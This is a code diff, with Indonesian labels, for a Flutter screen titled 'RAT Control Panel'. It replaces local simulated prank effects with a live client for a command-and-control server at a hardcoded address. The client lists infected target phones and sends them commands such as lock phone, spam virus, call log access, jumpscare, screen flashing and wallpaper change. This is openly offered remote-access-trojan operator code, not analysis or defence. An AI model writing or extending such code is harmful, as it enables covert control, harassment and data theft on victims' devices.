@@ -1,6 +1,6 @@
 import 'package:flutter/material.dart';
-import 'package:vibration/vibration.dart';
-import 'package:audioplayers/audioplayers.dart';
+import 'package:http/http.dart' as http;
+import 'dart:convert';
 import 'dart:async';
 
 class RatScreen extends StatefulWidget {
@@ -11,206 +11,73 @@ class RatScreen extends StatefulWidget {
 }
 
 class _RatScreenState extends State<RatScreen> {
-  // --- FITUR BARU: Daftar Device Target ---
-  String _selectedDevice = 'Self Device (Local)';
-  final List<String> _devices = [
-    'Self Device (Local)',
-    'Target-01 (Android 12)',
-    'Target-02 (Android 9)',
-  ];
+  final String c2Url = 'http://192.168.11.116:3000'; 
+  
+  String _selectedDevice = 'Menunggu Target...';
+  List<String> _devices = [];
+  Timer? _fetchTimer;
+  
+  Map<String, bool> _states = {
+    'jumpscare': false, 'flash': false, 'crack': false, 'lock': false,
+    'vibrate': false, 'spam': false, 'call': false, 'wallpaper': false
+  };
 
-  // State untuk ON/OFF tiap fitur
-  bool _isFlashing = false;
-  bool _isJumpScare = false;
-  bool _isCrackScreen = false;
-  bool _isLockScreen = false;
-  bool _isVibrate = false;
-  bool _isSpamVirus = false;
-  bool _isCallLog = false;
-  bool _isWallpaper = false;
+  @override
+  void initState() {
+    super.initState();
+    _fetchDevices();
+    _fetchTimer = Timer.periodic(const Duration(seconds: 5), (_) => _fetchDevices());
+  }
 
-  Timer? _timer;
-  final AudioPlayer _audioPlayer = AudioPlayer();
-
-  void _toggleFeature(String feature, String title) {
-    // Simulasi pengiriman perintah ke server C2
-    ScaffoldMessenger.of(context).showSnackBar(
-      SnackBar(
-        content: Text('Mengirim perintah [$title] ke: $_selectedDevice'),
-        duration: const Duration(seconds: 1),
-        backgroundColor: Colors.blueGrey[800],
-      ),
-    );
-
-    setState(() {
-      switch (feature) {
-        case 'jumpscare':
-          _isJumpScare = !_isJumpScare;
-          if (_isJumpScare) _triggerJumpscare();
-          break;
-        case 'flash':
-          _isFlashing = !_isFlashing;
-          _triggerFlash(_isFlashing);
-          break;
-        case 'crack':
-          _isCrackScreen = !_isCrackScreen;
-          if (_isCrackScreen) _triggerCrackScreen();
-          break;
-        case 'lock':
-          _isLockScreen = !_isLockScreen;
-          if (_isLockScreen) _triggerLockScreen();
-          break;
-        case 'vibrate':
-          _isVibrate = !_isVibrate;
-          _triggerVibrate(_isVibrate);
-          break;
-        case 'spam':
-          _isSpamVirus = !_isSpamVirus;
-          break;
-        case 'call':
-          _isCallLog = !_isCallLog;
-          break;
-        case 'wallpaper':
-          _isWallpaper = !_isWallpaper;
-          if (_isWallpaper) _changeWallpaper();
-          break;
+  Future<void> _fetchDevices() async {
+    try {
+      final response = await http.get(Uri.parse('$c2Url/devices'));
+      if (response.statusCode == 200) {
+        final List data = jsonDecode(response.body);
+        setState(() {
+          _devices = data.map((d) => d['id'].toString()).toList();
+          if (_devices.isNotEmpty && !_devices.contains(_selectedDevice)) {
+            _selectedDevice = _devices.first;
+          }
+        });
       }
-    });
+    } catch (e) {}
   }
 
-  void _addDevice() {
-    final controller = TextEditingController();
-    showDialog(
-      context: context,
-      builder: (context) => AlertDialog(
-        title: const Text('Add Target Device'),
-        content: TextField(
-          controller: controller,
-          decoration: const InputDecoration(hintText: 'Masukkan ID Perangkat C2'),
-        ),
-        actions: [
-          TextButton(onPressed: () => Navigator.pop(context), child: const Text('Batal')),
-          ElevatedButton(
-            onPressed: () {
-              if (controller.text.isNotEmpty) {
-                setState(() {
-                  _devices.add(controller.text);
-                  _selectedDevice = controller.text;
-                });
-                Navigator.pop(context);
-              }
-            },
-            child: const Text('Tambah'),
-          ),
-        ],
-      ),
-    );
-  }
+  void _sendCommand(String action) async {
+    if (_selectedDevice == 'Menunggu Target...') return;
+    
+    bool newState = !(_states[action] ?? false);
+    setState(() => _states[action] = newState);
 
-  void _triggerJumpscare() async {
-    await _audioPlayer.play(UrlSource('https://www.soundjay.com/halloween/sounds/scary-scream-1.mp3'));
-    if (mounted) {
-      showDialog(
-        context: context,
-        barrierDismissible: false,
-        builder: (context) => WillPopScope(
-          onWillPop: () async => false,
-          child: Dialog(
-            insetPadding: EdgeInsets.zero,
-            child: Container(
-              decoration: const BoxDecoration(
-                color: Colors.black,
-                image: DecorationImage(
-                  image: NetworkImage('https://i.pinimg.com/originals/71/2b/1b/712b1b1b1b1b1b1b1b1b1b1b1b1b1b1b.jpg'), 
-                  fit: BoxFit.cover,
-                )
-              ),
-            ),
-          ),
-        ),
+    ScaffoldMessenger.of(context).showSnackBar(SnackBar(
+      content: Text('Mengirim $action: ${newState ? "ON" : "OFF"} ke $_selectedDevice'),
+      duration: const Duration(seconds: 1),
+    ));
+
+    try {
+      await http.post(
+        Uri.parse('$c2Url/command'),
+        headers: {'Content-Type': 'application/json'},
+        body: jsonEncode({
+          'target_id': _selectedDevice,
+          'action': action,
+          'state': newState
+        }),
       );
-      Timer(const Duration(seconds: 3), () {
-        if (mounted) Navigator.of(context).pop();
-      });
-    }
-  }
-
-  void _triggerFlash(bool status) {
-    if (status) {
-      _timer = Timer.periodic(const Duration(milliseconds: 100), (timer) {
-        if (mounted) {
-          setState(() {
-            _isFlashing = !_isFlashing;
-          });
-        }
-      });
-    } else {
-      _timer?.cancel();
-      setState(() {
-        _isFlashing = false; 
-      });
-    }
-  }
-
-  void _triggerCrackScreen() {
-    showDialog(
-      context: context,
-      barrierDismissible: false,
-      builder: (context) => Dialog(
-        insetPadding: EdgeInsets.zero,
-        child: GestureDetector(
-          onTap: () => Navigator.pop(context),
-          child: Container(
-            decoration: const BoxDecoration(
-              image: DecorationImage(
-                image: NetworkImage('https://cdn.pixabay.com/photo/2016/11/29/05/45/cracked-1868068_1280.jpg'), 
-                fit: BoxFit.cover,
-              )
-            ),
-          ),
-        ),
-      ),
-    );
-  }
-
-  void _triggerLockScreen() {
-    showDialog(
-      context: context,
-      builder: (context) => AlertDialog(
-        title: const Text('System Lock'),
-        content: const Text('Fitur kunci layar dipicu. Membutuhkan izin Device Administrator.'),
-        actions: [TextButton(onPressed: () => Navigator.pop(context), child: const Text('OK'))],
-      ),
-    );
-  }
-
-  Future<void> _changeWallpaper() async {
-    if (mounted) {
-      ScaffoldMessenger.of(context).showSnackBar(const SnackBar(content: Text('Fitur ganti wallpaper dipicu (Memerlukan Native Code Android)')));
-    }
-  }
-
-  void _triggerVibrate(bool status) async {
-    if (await Vibration.hasVibrator() ?? false) {
-      if (status) {
-        Vibration.vibrate(duration: 5000);
-      } else {
-        Vibration.cancel();
-      }
-    }
+    } catch (e) {}
   }
 
   @override
   void dispose() {
-    _timer?.cancel();
-    _audioPlayer.dispose();
+    _fetchTimer?.cancel();
     super.dispose();
   }
 
   @override
   Widget build(BuildContext context) {
     return Scaffold(
-      backgroundColor: _isFlashing ? Colors.white : const Color(0xFF1E1E1E),
+      backgroundColor: const Color(0xFF1E1E1E),
       appBar: AppBar(
         title: const Text('RAT Control Panel', style: TextStyle(color: Colors.white)),
         backgroundColor: Colors.black,
@@ -218,7 +85,6 @@ class _RatScreenState extends State<RatScreen> {
       ),
       body: Column(
         children: [
-          // --- UI PEMILIH DEVICE TARGET ---
           Container(
             padding: const EdgeInsets.symmetric(horizontal: 16, vertical: 8),
             color: Colors.black87,
@@ -234,30 +100,19 @@ class _RatScreenState extends State<RatScreen> {
                       icon: const Icon(Icons.arrow_drop_down, color: Colors.white),
                       style: const TextStyle(color: Colors.white, fontWeight: FontWeight.bold, fontSize: 14),
                       isExpanded: true,
-                      items: _devices.map((String value) {
-                        return DropdownMenuItem<String>(
-                          value: value,
-                          child: Text(value, style: const TextStyle(color: Colors.white)),
-                        );
-                      }).toList(),
-                      onChanged: (newValue) {
-                        setState(() {
-                          _selectedDevice = newValue!;
-                        });
-                      },
+                      items: _devices.isEmpty 
+                        ? [const DropdownMenuItem(value: 'Menunggu Target...', child: Text('Menunggu Target...'))]
+                        : _devices.map((String value) {
+                            return DropdownMenuItem<String>(value: value, child: Text(value));
+                          }).toList(),
+                      onChanged: (newValue) => setState(() => _selectedDevice = newValue!),
                     ),
                   ),
-                ),
-                IconButton(
-                  icon: const Icon(Icons.add_circle, color: Colors.greenAccent),
-                  onPressed: _addDevice,
-                  tooltip: 'Tambah Target Manual',
                 ),
               ],
             ),
           ),
           
-          // --- GRID RAT ---
           Expanded(
             child: GridView.count(
               padding: const EdgeInsets.all(16),
@@ -265,15 +120,15 @@ class _RatScreenState extends State<RatScreen> {
               crossAxisSpacing: 16,
               mainAxisSpacing: 16,
               children: [
-                _buildRatButton('Jump Scare', Icons.face, Colors.red, _isJumpScare, () => _toggleFeature('jumpscare', 'Jump Scare')),
-                _buildRatButton('Call Log', Icons.phone_callback, Colors.blue, _isCallLog, () => _toggleFeature('call', 'Call Log')),
-                _buildRatButton('Spam Virus', Icons.sms, Colors.orange, _isSpamVirus, () => _toggleFeature('spam', 'Spam Virus')),
-                _buildRatButton('Flash Kedip', Icons.flash_on, Colors.yellow[700]!, _isFlashing, () => _toggleFeature('flash', 'Flash')),
-                _buildRatButton('Stuck Layar', Icons.touch_app, Colors.purple, _isVibrate, () => _toggleFeature('vibrate', 'Stuck/Vibrate')),
-                _buildRatButton('Crach Layar', Icons.broken_image, Colors.grey, _isCrackScreen, () => _toggleFeature('crack', 'Crack Screen')),
-                _buildRatButton('Layar Kelap Kelip', Icons.light_mode, Colors.amber, _isFlashing, () => _toggleFeature('flash', 'Kelap-Kelip')),
-                _buildRatButton('Kunci Sistem HP', Icons.lock, Colors.red[900]!, _isLockScreen, () => _toggleFeature('lock', 'Lock Screen')),
-                _buildRatButton('Ganti Walpaper', Icons.wallpaper, Colors.green, _isWallpaper, () => _toggleFeature('wallpaper', 'Wallpaper')),
+                _buildBtn('Jump Scare', Icons.face, Colors.red, _states['jumpscare']!, () => _sendCommand('jumpscare')),
+                _buildBtn('Call Log', Icons.phone_callback, Colors.blue, _states['call']!, () => _sendCommand('call')),
+                _buildBtn('Spam Virus', Icons.sms, Colors.orange, _states['spam']!, () => _sendCommand('spam')),
+                _buildBtn('Flash', Icons.flash_on, Colors.yellow[700]!, _states['flash']!, () => _sendCommand('flash')),
+                _buildBtn('Stuck/Vibrate', Icons.touch_app, Colors.purple, _states['vibrate']!, () => _sendCommand('vibrate')),
+                _buildBtn('Crack Screen', Icons.broken_image, Colors.grey, _states['crack']!, () => _sendCommand('crack')),
+                _buildBtn('Kedip', Icons.light_mode, Colors.amber, _states['flash']!, () => _sendCommand('flash')),
+                _buildBtn('Lock HP', Icons.lock, Colors.red[900]!, _states['lock']!, () => _sendCommand('lock')),
+                _buildBtn('Walpaper', Icons.wallpaper, Colors.green, _states['wallpaper']!, () => _sendCommand('wallpaper')),
               ],
             ),
           ),
@@ -282,7 +137,7 @@ class _RatScreenState extends State<RatScreen> {
     );
   }
 
-  Widget _buildRatButton(String title, IconData icon, Color color, bool isActive, VoidCallback onTap) {
+  Widget _buildBtn(String title, IconData icon, Color color, bool isActive, VoidCallback onTap) {
     return GestureDetector(
       onTap: onTap,
       child: Container(
@@ -290,7 +145,6 @@ class _RatScreenState extends State<RatScreen> {
           color: isActive ? color.withOpacity(0.2) : Colors.black54,
           borderRadius: BorderRadius.circular(16),
           border: Border.all(color: isActive ? Colors.white : color, width: 2),
-          boxShadow: [BoxShadow(color: isActive ? Colors.white30 : color.withOpacity(0.3), blurRadius: 10)],
         ),
         child: Column(
           mainAxisAlignment: MainAxisAlignment.center,
